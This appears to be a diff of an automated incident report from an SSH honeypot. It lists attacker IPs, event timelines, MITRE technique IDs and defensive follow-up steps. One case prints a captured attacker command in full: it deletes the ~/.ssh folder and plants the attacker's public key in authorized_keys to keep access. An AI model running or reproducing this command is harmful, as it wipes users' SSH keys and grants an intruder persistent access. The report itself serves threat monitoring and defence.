+| `2026-12-05 07:11:29` | `cowrie.client.version` |
+| `2026-12-05 07:11:29` | `cowrie.client.kex` |
+| `2026-12-05 07:11:29` | `cowrie.login.success` |
+| `2026-12-05 07:11:29` | `cowrie.direct-tcpip.request` |
+| `2026-12-05 07:11:29` | `cowrie.direct-tcpip.data` |
+| `2026-12-05 07:11:29` | `cowrie.session.closed` |
+
+**Recommended Actions:**
+- [ ] Submit `176.53.159[.]196` to AbuseIPDB if not already reported
+- [ ] Block `176.53.159[.]196` at perimeter firewall / security group
+- [ ] Investigate TCP tunnel target — port forwarding via honeypot
+- [ ] Confirm tunnel target is not internal infrastructure
+- [ ] Escalate to Tier 2 if pattern repeats next shift
+
+### 🔴 HIGH · IR-47984c4e6f07
+
+| Field | Detail |
+|---|---|
+| **Source IP** | `192.255.209[.]14` |
+| **First Seen** | 2026-12-05 07:11 |
+| **Last Seen** | 2026-12-05 07:11 |
+| **Session Duration** | 0s |
+| **Login Attempts** | 1 |
+| **Auth Success** | ✅ Yes — session established |
+| **TCP Tunnel** | ⚠️ `cowrie.direct-tcpip` — port forwarding / proxy attempt |
+| **TTPs (MITRE)** | T1078 · T1592 |
+
+**Attack Timeline:**
+
+| Time (UTC) | Event |
+|---|---|
+| `2026-12-05 07:11:52` | `cowrie.session.connect` |
+| `2026-12-05 07:11:52` | `cowrie.client.version` |
+| `2026-12-05 07:11:52` | `cowrie.client.kex` |
+| `2026-12-05 07:11:52` | `cowrie.login.success` |
+| `2026-12-05 07:11:52` | `cowrie.direct-tcpip.request` |
+| `2026-12-05 07:11:52` | `cowrie.direct-tcpip.ja4` |
+| `2026-12-05 07:11:52` | `cowrie.direct-tcpip.data` |
+| `2026-12-05 07:11:52` | `cowrie.session.closed` |
+
+**Recommended Actions:**
+- [ ] Submit `192.255.209[.]14` to AbuseIPDB if not already reported
+- [ ] Block `192.255.209[.]14` at perimeter firewall / security group
+- [ ] Investigate TCP tunnel target — port forwarding via honeypot
+- [ ] Confirm tunnel target is not internal infrastructure
+- [ ] Escalate to Tier 2 if pattern repeats next shift
+
+### 🔴 HIGH · IR-8ce4f52f5b08
+
+| Field | Detail |
+|---|---|
+| **Source IP** | `172.191.94[.]172` |
+| **First Seen** | 2026-12-05 07:14 |
+| **Last Seen** | 2026-12-05 07:14 |
+| **Session Duration** | 4s |
+| **Login Attempts** | 1 |
+| **Auth Success** | ✅ Yes — session established |
+| **Commands Executed** | `cd ~; chattr -ia .ssh; lockr -ia .ssh, cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~` |
+| **Download Attempts** | a8460f446be540410004b1a8db4083773fa46f7fe76fa84219c93daa1669f8f2 |
+| **TTPs (MITRE)** | T1021.004 · T1078 · T1105 · T1592 |
+
+**Attack Timeline:**
+
+| Time (UTC) | Event |
+|---|---|
+| `2026-12-05 07:14:54` | `cowrie.session.connect` |
+| `2026-12-05 07:14:54` | `cowrie.client.version` |
+| `2026-12-05 07:14:54` | `cowrie.client.kex` |
+| `2026-12-05 07:14:54` | `cowrie.login.success` |
+| `2026-12-05 07:14:54` | `cowrie.session.params` |
+| `2026-12-05 07:14:54` | `cowrie.command.input` |
+| `2026-12-05 07:14:54` | `cowrie.command.failed` |
+| `2026-12-05 07:14:54` | `cowrie.log.closed` |
+| `2026-12-05 07:14:55` | `cowrie.session.params` |
+| `2026-12-05 07:14:55` | `cowrie.command.input` |
+| `2026-12-05 07:14:55` | `cowrie.session.file_download` |
+| `2026-12-05 07:14:55` | `cowrie.log.closed` |
+| `2026-12-05 07:14:58` | `cowrie.session.closed` |
+
+**Recommended Actions:**
+- [ ] Submit `172.191.94[.]172` to AbuseIPDB if not already reported
+- [ ] Block `172.191.94[.]172` at perimeter firewall / security group
+- [ ] Review commands for lateral movement indicators
+- [ ] Submit download hash(es) to VirusTotal
+- [ ] Run Tool 31 malware analyzer on captured payload(s)
+- [ ] Escalate to Tier 2 if pattern repeats next shift
+
+### Additional priority cases (261) — compact view
 
 | Case | Severity | Source IP | First Seen | Auth | Cmds | DL | TTPs |
 |---|---|---|---|---|---|---|---|
-| IR-97a296c5e24a | HIGH | `195.178.110[.]217` | 2026-12-05 00:22 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-af8d3078808a | HIGH | `49.37.214[.]53` | 2026-12-05 00:23 | Y | 2 | 1 | `T1021.004 · T1078 · T1105` |
-| IR-dceae1b70dba | HIGH | `195.178.110[.]217` | 2026-12-05 00:23 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-4ccdcce9cb58 | HIGH | `49.37.214[.]53` | 2026-12-05 00:24 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-f44deb96059f | HIGH | `195.178.110[.]217` | 2026-12-05 00:25 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-59811b35c8ac | HIGH | `195.178.110[.]217` | 2026-12-05 00:26 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-e1dc479878c5 | HIGH | `195.178.110[.]217` | 2026-12-05 00:27 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-65516acf6200 | HIGH | `195.178.110[.]217` | 2026-12-05 00:29 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-6df8ed5a996a | HIGH | `195.178.110[.]217` | 2026-12-05 00:30 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-a4cfb0a79fa2 | HIGH | `195.178.110[.]217` | 2026-12-05 00:31 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-23b7ea6f580f | HIGH | `195.178.110[.]217` | 2026-12-05 00:33 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-b40cc3c4dad5 | HIGH | `195.178.110[.]217` | 2026-12-05 00:34 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-af4452e46e68 | HIGH | `195.178.110[.]217` | 2026-12-05 00:35 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-63dae42961e0 | HIGH | `31.59.120[.]158` | 2026-12-05 00:35 | Y | 1 | 0 | `T1078 · T1592` |
-| IR-a817a54e31dc | HIGH | `195.178.110[.]217` | 2026-12-05 00:36 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-bb9a71b0d824 | HIGH | `195.178.110[.]217` | 2026-12-05 00:38 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-dcc7439ba436 | HIGH | `78.128.112[.]74` | 2026-12-05 00:38 | Y | 1 | 0 | `T1078 · T1592` |
-| IR-3d6ee507e1d0 | HIGH | `195.178.110[.]217` | 2026-12-05 00:39 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-dbd362b67e9a | HIGH | `195.178.110[.]217` | 2026-12-05 00:40 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-ab596bc23e0c | HIGH | `195.178.110[.]217` | 2026-12-05 00:41 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-b955f768c2f3 | HIGH | `195.178.110[.]217` | 2026-12-05 00:43 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-74c6319f916e | HIGH | `195.178.110[.]217` | 2026-12-05 00:44 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-90b3b232e6bb | HIGH | `195.178.110[.]217` | 2026-12-05 00:45 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-3b9e2a9686b5 | HIGH | `195.178.110[.]217` | 2026-12-05 00:47 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-b6dd57c4862d | HIGH | `195.178.110[.]217` | 2026-12-05 00:48 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-acf42b50f5b0 | HIGH | `195.178.110[.]217` | 2026-12-05 00:49 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-8f3edb36ce4f | HIGH | `195.178.110[.]217` | 2026-12-05 00:51 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-9838d569ad6f | HIGH | `195.178.110[.]217` | 2026-12-05 00:52 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-c267f9d70ee1 | HIGH | `195.178.110[.]217` | 2026-12-05 00:53 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-a9aa78bc2e36 | HIGH | `195.178.110[.]217` | 2026-12-05 00:54 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-7913cfc6250c | HIGH | `195.178.110[.]217` | 2026-12-05 00:56 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-b444626bd55b | HIGH | `195.178.110[.]217` | 2026-12-05 00:57 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-d35ff6cf9f34 | HIGH | `195.178.110[.]217` | 2026-12-05 00:58 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-c96ea88700a2 | HIGH | `195.178.110[.]217` | 2026-12-05 00:59 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-49bb84ba69b6 | HIGH | `193.47.62[.]152` | 2026-12-05 01:14 | Y | 1 | 0 | `T1078 · T1592` |
-| IR-e8783fa5dd3e | HIGH | `209.99.190[.]186` | 2026-12-05 01:25 | Y | 1 | 0 | `T1078 · T1592` |
-| IR-d770e68b78a8 | HIGH | `193.32.162[.]84` | 2026-12-05 01:31 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-b38d14c1d595 | HIGH | `121.227.31[.]13` | 2026-12-05 01:32 | Y | 2 | 1 | `T1021.004 · T1078 · T1105` |
-| IR-b496e0987250 | HIGH | `121.227.31[.]13` | 2026-12-05 01:32 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-f36d984c4567 | HIGH | `193.32.162[.]84` | 2026-12-05 01:33 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-bda6b16dd256 | HIGH | `123.58.198[.]35` | 2026-12-05 01:35 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-60b0f48b74a1 | HIGH | `193.32.162[.]84` | 2026-12-05 01:38 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-e33f5c35d6b3 | HIGH | `193.32.162[.]84` | 2026-12-05 01:41 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-1566b0ad2a08 | HIGH | `45.198.224[.]192` | 2026-12-05 01:44 | Y | 2 | 0 | `T1078` |
-| IR-53a217961c29 | HIGH | `222.215.159[.]14` | 2026-12-05 01:45 | Y | 1 | 0 | `T1078 · T1592` |
-| IR-2e8d828ec6c2 | HIGH | `193.32.162[.]84` | 2026-12-05 01:45 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-2ffb41b1416d | HIGH | `193.32.162[.]84` | 2026-12-05 01:48 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-9b972748f7c9 | HIGH | `80.94.95[.]118` | 2026-12-05 01:50 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-a6925d20fb7e | HIGH | `77.90.185[.]29` | 2026-12-05 01:50 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-9e7964d4ba39 | HIGH | `193.32.162[.]84` | 2026-12-05 01:50 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-1182922dcca2 | HIGH | `193.32.162[.]84` | 2026-12-05 01:52 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-5b205a6ce873 | HIGH | `103.172.28[.]62` | 2026-12-05 01:53 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-fc66e19a21af | HIGH | `193.32.162[.]84` | 2026-12-05 01:55 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-20041914e411 | HIGH | `193.32.162[.]84` | 2026-12-05 01:59 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-d9ad75f907f8 | HIGH | `193.47.62[.]152` | 2026-12-05 02:00 | Y | 1 | 0 | `T1078 · T1592` |
-| IR-912652723c0b | HIGH | `209.99.190[.]186` | 2026-12-05 02:01 | Y | 1 | 0 | `T1078 · T1592` |
-| IR-a7af5c26d8a0 | HIGH | `193.32.162[.]84` | 2026-12-05 02:01 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-8b489fa01d05 | HIGH | `138.226.239[.]234` | 2026-12-05 02:05 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-6940bdb19f3e | HIGH | `193.32.162[.]84` | 2026-12-05 02:06 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-b774b45afc5e | HIGH | `176.53.159[.]196` | 2026-12-05 02:07 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-464f6cc63ba2 | HIGH | `193.32.162[.]84` | 2026-12-05 02:08 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-9432eb0036f3 | HIGH | `80.94.95[.]116` | 2026-12-05 02:08 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-bd5c89284dc2 | HIGH | `193.32.162[.]84` | 2026-12-05 02:10 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-7765c4ee0f3d | HIGH | `193.32.162[.]84` | 2026-12-05 02:12 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-faf9abcf29aa | HIGH | `193.32.162[.]84` | 2026-12-05 02:14 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-0c70e638408a | HIGH | `193.32.162[.]84` | 2026-12-05 02:15 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-3c67aabedb98 | HIGH | `80.94.95[.]115` | 2026-12-05 02:19 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-f4bb8123b3b3 | HIGH | `193.32.162[.]84` | 2026-12-05 02:23 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
-| IR-dfadbd24e49d | HIGH | `138.226.239[.]233` | 2026-12-05 02:47 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-0374f8436fd5 | HIGH | `92.118.39[.]50` | 2026-12-05 02:52 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-2f65b33c809f | HIGH | `195.178.110[.]204` | 2026-12-05 02:59 | Y | 0 | 0 | `T1078` |
-| IR-e6336aa4bbaf | HIGH | `121.229.9[.]110` | 2026-12-05 03:03 | Y | 2 | 1 | `T1021.004 · T1078 · T1105` |
-| IR-0071c948e989 | HIGH | `121.229.9[.]110` | 2026-12-05 03:03 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-68b0e8360fea | HIGH | `61.171.65[.]219` | 2026-12-05 03:39 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-752345224f6e | HIGH | `179.176.210[.]17` | 2026-12-05 03:52 | Y | 2 | 1 | `T1021.004 · T1078 · T1105` |
-| IR-1e3d25a9308a | HIGH | `179.176.210[.]17` | 2026-12-05 03:52 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-05f808effb32 | HIGH | `77.90.185[.]29` | 2026-12-05 03:55 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-cb2ebd28bf58 | HIGH | `209.99.190[.]186` | 2026-12-05 04:01 | Y | 1 | 0 | `T1078 · T1592` |
-| IR-01a8fc92b81b | HIGH | `193.47.62[.]152` | 2026-12-05 04:01 | Y | 1 | 0 | `T1078 · T1592` |
-| IR-2a8688b018a9 | HIGH | `138.226.239[.]233` | 2026-12-05 04:01 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-2bf778bb281a | HIGH | `80.94.95[.]116` | 2026-12-05 04:04 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-88357b1f6916 | HIGH | `138.226.239[.]234` | 2026-12-05 04:12 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-dbfef1f3d5b3 | HIGH | `118.196.33[.]88` | 2026-12-05 04:18 | Y | 1 | 0 | `T1078 · T1592` |
-| IR-8707d28669ac | HIGH | `35.210.54[.]245` | 2026-12-05 04:26 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-7014ca5c0fa8 | HIGH | `165.227.204[.]92` | 2026-12-05 04:32 | Y | 0 | 0 | `T1078 · T1592` |
-| IR-32c790050b09 | HIGH | `80.94.95[.]115` | 2026-12-05 04:35 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-e8058b31a194 | HIGH | `172.191.94[.]172` | 2026-12-05 07:14 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-bbd5041ab2c8 | HIGH | `35.210.160[.]81` | 2026-12-05 07:23 | Y | 3 | 0 | `T1078` |
+| IR-269a7fe28199 | HIGH | `35.210.99[.]213` | 2026-12-05 07:33 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-098415324927 | HIGH | `172.236.228[.]220` | 2026-12-05 07:34 | Y | 3 | 0 | `T1078` |
+| IR-3ec0447c2f68 | HIGH | `195.178.110[.]217` | 2026-12-05 07:35 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-e566e39a650c | HIGH | `195.178.110[.]217` | 2026-12-05 07:37 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-de121c257017 | HIGH | `195.178.110[.]217` | 2026-12-05 07:38 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-0fb4dd6e14f9 | HIGH | `195.178.110[.]217` | 2026-12-05 07:40 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-35ec3aa47f98 | HIGH | `195.178.110[.]217` | 2026-12-05 07:41 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-cb08e6c7af18 | HIGH | `195.178.110[.]217` | 2026-12-05 07:43 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-e969c16cb18e | HIGH | `195.178.110[.]217` | 2026-12-05 07:45 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-1bcf6dd1bd80 | HIGH | `195.178.110[.]217` | 2026-12-05 07:46 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-0253a563e19b | HIGH | `195.178.110[.]217` | 2026-12-05 07:47 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-8bb55d31f561 | HIGH | `195.178.110[.]217` | 2026-12-05 07:48 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-96ddec8075c8 | HIGH | `195.178.110[.]217` | 2026-12-05 07:49 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-c3b96572162a | HIGH | `195.178.110[.]217` | 2026-12-05 07:50 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-231719fa8ebb | HIGH | `195.178.110[.]217` | 2026-12-05 07:51 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-5be043cb3efe | HIGH | `195.178.110[.]217` | 2026-12-05 07:52 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-28d06f9f32a5 | HIGH | `195.178.110[.]217` | 2026-12-05 07:53 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-23ce40c4153e | HIGH | `195.178.110[.]217` | 2026-12-05 07:54 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-1e4376c081ff | HIGH | `195.178.110[.]217` | 2026-12-05 07:56 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-172fe3a178aa | HIGH | `195.178.110[.]217` | 2026-12-05 07:57 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-2f61e00c10ed | HIGH | `195.178.110[.]217` | 2026-12-05 07:58 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-a93ae830ac95 | HIGH | `195.178.110[.]217` | 2026-12-05 07:59 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-38b90cac867e | HIGH | `209.99.190[.]186` | 2026-12-05 08:00 | Y | 1 | 0 | `T1078 · T1592` |
+| IR-5ee0e4502447 | HIGH | `195.178.110[.]217` | 2026-12-05 08:00 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-b8486ed0ec78 | HIGH | `195.178.110[.]217` | 2026-12-05 08:01 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-d37a86841039 | HIGH | `195.178.110[.]217` | 2026-12-05 08:02 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-8b311a94f0b7 | HIGH | `138.226.239[.]234` | 2026-12-05 08:03 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-1821d112c554 | HIGH | `195.178.110[.]217` | 2026-12-05 08:03 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-77dbd70f5fdd | HIGH | `195.178.110[.]217` | 2026-12-05 08:04 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-be6c1c94f31a | HIGH | `177.130.250[.]31` | 2026-12-05 08:05 | Y | 16 | 1 | `T1021.004 · T1078 · T1083` |
+| IR-5507ef48ccfb | HIGH | `195.178.110[.]217` | 2026-12-05 08:05 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-bc37223c0fb4 | HIGH | `80.94.95[.]115` | 2026-12-05 08:06 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-294f911bf5ca | HIGH | `195.178.110[.]217` | 2026-12-05 08:06 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-02bb1f8fbff6 | HIGH | `138.226.239[.]233` | 2026-12-05 08:07 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-3209213dee03 | HIGH | `80.94.95[.]118` | 2026-12-05 08:07 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-ff3175a606ff | HIGH | `2.57.122[.]168` | 2026-12-05 08:08 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-caa9328086e1 | HIGH | `195.178.110[.]217` | 2026-12-05 08:09 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-f02664d4274a | HIGH | `195.178.110[.]217` | 2026-12-05 08:10 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-17df8a66343e | HIGH | `77.90.185[.]29` | 2026-12-05 08:10 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-eaafa8388935 | HIGH | `43.128.232[.]117` | 2026-12-05 08:10 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-da6a1524c954 | HIGH | `2.57.122[.]168` | 2026-12-05 08:11 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-d80bc5412c45 | HIGH | `195.178.110[.]217` | 2026-12-05 08:11 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-3a08873df3de | HIGH | `195.178.110[.]217` | 2026-12-05 08:12 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-bc329e3ca4bb | HIGH | `2.57.122[.]168` | 2026-12-05 08:13 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-72ea408ebb0e | HIGH | `195.178.110[.]217` | 2026-12-05 08:13 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-e749a2530f4d | HIGH | `195.178.110[.]217` | 2026-12-05 08:14 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-476978b182ca | HIGH | `2.57.122[.]168` | 2026-12-05 08:15 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-10cf5328862f | HIGH | `195.178.110[.]217` | 2026-12-05 08:15 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-d579700fe244 | HIGH | `195.178.110[.]217` | 2026-12-05 08:16 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-e2c800faad7c | HIGH | `2.57.122[.]168` | 2026-12-05 08:17 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-da2aff303150 | HIGH | `195.178.110[.]217` | 2026-12-05 08:18 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-b8589fc5a223 | HIGH | `195.178.110[.]217` | 2026-12-05 08:19 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-921c84a2848f | HIGH | `2.57.122[.]168` | 2026-12-05 08:19 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-ecbb22c7c3d4 | HIGH | `195.178.110[.]217` | 2026-12-05 08:20 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-8cd0efefeebe | HIGH | `195.178.110[.]217` | 2026-12-05 08:21 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-a0895405c1ec | HIGH | `195.178.110[.]217` | 2026-12-05 08:22 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-fb66dc8ca9fb | HIGH | `195.178.110[.]217` | 2026-12-05 08:23 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-496ed9c61a7a | HIGH | `176.53.159[.]196` | 2026-12-05 08:24 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-b0a853bf2c42 | HIGH | `2.57.122[.]168` | 2026-12-05 08:24 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-278ba613fce9 | HIGH | `195.178.110[.]217` | 2026-12-05 08:24 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-a29d912c9d84 | HIGH | `195.178.110[.]217` | 2026-12-05 08:25 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-549c32ec0f1b | HIGH | `2.57.122[.]168` | 2026-12-05 08:26 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-5b59b696d303 | HIGH | `195.178.110[.]217` | 2026-12-05 08:26 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-bcc98072acd9 | HIGH | `201.76.120[.]30` | 2026-12-05 08:27 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-0eeab548a51d | HIGH | `195.178.110[.]217` | 2026-12-05 08:27 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-a02c431ecf92 | HIGH | `80.94.95[.]116` | 2026-12-05 08:27 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-13bdf92a3016 | HIGH | `2.57.122[.]168` | 2026-12-05 08:28 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-beaf2c7529dc | HIGH | `195.178.110[.]217` | 2026-12-05 08:28 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-687171c31205 | HIGH | `195.178.110[.]217` | 2026-12-05 08:29 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-59cfcb22ae36 | HIGH | `45.198.224[.]192` | 2026-12-05 08:30 | Y | 2 | 0 | `T1078` |
+| IR-0366b72c42b5 | HIGH | `195.178.110[.]217` | 2026-12-05 08:30 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-a59a78f2a2d6 | HIGH | `2.57.122[.]168` | 2026-12-05 08:31 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-0db98d49d254 | HIGH | `121.184.144[.]232` | 2026-12-05 08:32 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-56753a78cebc | HIGH | `195.178.110[.]217` | 2026-12-05 08:32 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-106eea5a98bd | HIGH | `110.227.221[.]101` | 2026-12-05 08:32 | Y | 0 | 0 | `T1078 · T1592` |
+| IR-c30cdb9411ab | HIGH | `195.178.110[.]217` | 2026-12-05 08:33 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-982de955c108 | HIGH | `2.57.122[.]168` | 2026-12-05 08:33 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-d059dc2ddfc5 | HIGH | `195.178.110[.]217` | 2026-12-05 08:34 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-7dece06fa1d8 | HIGH | `195.178.110[.]217` | 2026-12-05 08:35 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-d711edf181b7 | HIGH | `2.57.122[.]168` | 2026-12-05 08:35 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-112fe254969e | HIGH | `195.178.110[.]217` | 2026-12-05 08:36 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-498e1367c85b | HIGH | `195.178.110[.]217` | 2026-12-05 08:37 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-693fdcb55731 | HIGH | `2.57.122[.]168` | 2026-12-05 08:38 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
+| IR-1ab02fcfe78d | HIGH | `195.178.110[.]217` | 2026-12-05 08:38 | Y | 42 | 0 | `T1059.004 · T1078 · T1592` |
